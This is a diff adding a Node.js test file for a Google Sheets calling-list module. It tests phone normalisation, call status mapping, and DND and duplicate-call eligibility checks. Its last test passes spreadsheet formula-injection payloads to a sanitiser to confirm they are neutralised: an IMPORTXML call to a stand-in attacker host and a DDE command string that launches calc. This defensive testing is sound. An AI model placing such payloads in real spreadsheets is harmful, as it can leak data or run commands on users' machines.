@@ -1,0 +1,133 @@
+import test from 'node:test';
+import assert from 'node:assert/strict';
+import {
+  columnIndexToLetter,
+  detectSheetColumns,
+  extractSpreadsheetId,
+  normalizeCallStatus,
+  normalizeIndianPhone,
+  parseSheetValuesToCustomers,
+  sanitizeSheetCellValue,
+  validateCustomerCallEligibility,
+} from './sheetSchema';
+
+test('extractSpreadsheetId parses full Google Sheets URLs and rejects invalid values', () => {
+  assert.equal(
+    extractSpreadsheetId(
+      'https://docs.google.com/spreadsheets/d/1BxiMVs0XRA5nFMdKvBdBZjgmUUqptlbs74OgvE2upms/edit#gid=0'
+    ),
+    '1BxiMVs0XRA5nFMdKvBdBZjgmUUqptlbs74OgvE2upms'
+  );
+  assert.equal(extractSpreadsheetId('1BxiMVs0XRA5nFMdKvBdBZjgmUUqptlbs74OgvE2upms'), '1BxiMVs0XRA5nFMdKvBdBZjgmUUqptlbs74OgvE2upms');
+  assert.equal(extractSpreadsheetId(''), null);
+  assert.equal(extractSpreadsheetId('short'), null);
+  assert.equal(extractSpreadsheetId('https://example.com/not-a-sheet'), null);
+});
+
+test('columnIndexToLetter converts 0-based indices to Google Sheets A1 letters', () => {
+  assert.equal(columnIndexToLetter(0), 'A');
+  assert.equal(columnIndexToLetter(5), 'F');
+  assert.equal(columnIndexToLetter(25), 'Z');
+  assert.equal(columnIndexToLetter(26), 'AA');
+});
+
+test('normalizeCallStatus maps raw sheet values strictly into the 6 canonical statuses', () => {
+  assert.equal(normalizeCallStatus(''), 'Pending');
+  assert.equal(normalizeCallStatus('Pending'), 'Pending');
+  assert.equal(normalizeCallStatus('in-progress'), 'Calling');
+  assert.equal(normalizeCallStatus('Completed'), 'Completed');
+  assert.equal(normalizeCallStatus('Called'), 'Completed');
+  assert.equal(normalizeCallStatus('no-answer'), 'No Answer');
+  assert.equal(normalizeCallStatus('Busy'), 'Busy');
+  assert.equal(normalizeCallStatus('Failed'), 'Failed');
+});
+
+test('parseSheetValuesToCustomers extracts standard and extra dynamic columns without fabricating rows', () => {
+  const sheetValues = [
+    ['Customer Name', 'Phone Number', 'Email', 'Company Name', 'Location', 'Call Status', 'Plan Tier', 'DND'],
+    ['Aarav Mehta', '9820411209', 'aarav@acme.in', 'Acme Retail', 'Mumbai', '', 'Enterprise', 'No'],
+    ['', '', '', '', '', '', '', ''],
+    ['Neha Kapoor', '+91 98112 94830', 'neha@verve.in', 'Verve Labs', 'Bengaluru', 'Completed', 'Growth', 'Yes'],
+  ];
+
+  const parsed = parseSheetValuesToCustomers(sheetValues);
+  assert.equal(parsed.customers.length, 2);
+  assert.deepEqual(parsed.columnMap.extraColumns, [{ index: 6, header: 'Plan Tier' }]);
+
+  const [first, second] = parsed.customers;
+  assert.equal(first.rowNumber, 2);
+  assert.equal(first.normalizedPhone, '+919820411209');
+  assert.equal(first.status, 'Pending');
+  assert.equal(first.dndBlocked, false);
+  assert.equal(first.extraFields['Plan Tier'], 'Enterprise');
+
+  assert.equal(second.rowNumber, 4);
+  assert.equal(second.status, 'Completed');
+  assert.equal(second.dndBlocked, true);
+});
+
+test('validateCustomerCallEligibility enforces sheet match, DND compliance, and duplicate call prevention', () => {
+  const parsed = parseSheetValuesToCustomers([
+    ['Name', 'Phone', 'Call Status', 'DND'],
+    ['Aarav', '9820411209', 'Pending', 'No'],
+    ['Riya', '9811294830', 'Completed', 'No'],
+    ['Kabir', '9717833910', 'Pending', 'Yes'],
+  ]);
+
+  const [aarav, riya, kabir] = parsed.customers;
+
+  // Eligible pending customer with matching phone
+  assert.equal(
+    validateCustomerCallEligibility(aarav, { expectedPhone: '+919820411209' }).eligible,
+    true
+  );
+
+  // Blocks mismatched / external phone number
+  const mismatch = validateCustomerCallEligibility(aarav, { expectedPhone: '+919999999999' });
+  assert.equal(mismatch.eligible, false);
+  assert.match(mismatch.reason || '', /mismatch/i);
+
+  // Blocks duplicate call unless retry is explicitly authorized
+  const dupBlocked = validateCustomerCallEligibility(riya, { expectedPhone: '+919811294830' });
+  assert.equal(dupBlocked.eligible, false);
+  assert.equal(dupBlocked.requiresRetryAuth, true);
+
+  // Allows duplicate call when explicitly authorized
+  const retryAllowed = validateCustomerCallEligibility(riya, {
+    expectedPhone: '+919811294830',
+    allowRetry: true,
+  });
+  assert.equal(retryAllowed.eligible, true);
+
+  // Blocks DND customer
+  const dndResult = validateCustomerCallEligibility(kabir, {
+    expectedPhone: '+919717833910',
+    respectDndColumn: true,
+  });
+  assert.equal(dndResult.eligible, false);
+  assert.match(dndResult.reason || '', /DND/i);
+});
+
+test('normalizeIndianPhone and detectSheetColumns handle minimal sheets cleanly', () => {
+  assert.equal(normalizeIndianPhone('09876543210').normalized, '+919876543210');
+  assert.equal(normalizeIndianPhone('123').valid, false);
+
+  const cols = detectSheetColumns(['Full Name', 'Mobile', 'City', 'Status']);
+  assert.equal(cols.nameIndex, 0);
+  assert.equal(cols.phoneIndex, 1);
+  assert.equal(cols.locationIndex, 2);
+  assert.equal(cols.statusIndex, 3);
+  assert.equal(cols.emailIndex, -1);
+});
+
+test('sanitizeSheetCellValue neutralizes spreadsheet formula prefixes and enforces length limits', () => {
+  assert.equal(
+    sanitizeSheetCellValue('=IMPORTXML("https://attacker.example", "//a")'),
+    '\'=IMPORTXML("https://attacker.example", "//a")'
+  );
+  assert.equal(sanitizeSheetCellValue('+CMD|\' /C calc\'!A0'), '\'+CMD|\' /C calc\'!A0');
+  assert.equal(sanitizeSheetCellValue('-2+3'), '\'-2+3');
+  assert.equal(sanitizeSheetCellValue('@SUM(A1:A5)'), '\'@SUM(A1:A5)');
+  assert.equal(sanitizeSheetCellValue('Customer asked for callback tomorrow.'), 'Customer asked for callback tomorrow.');
+  assert.equal(sanitizeSheetCellValue('x'.repeat(50), 20).length, 20);
+});
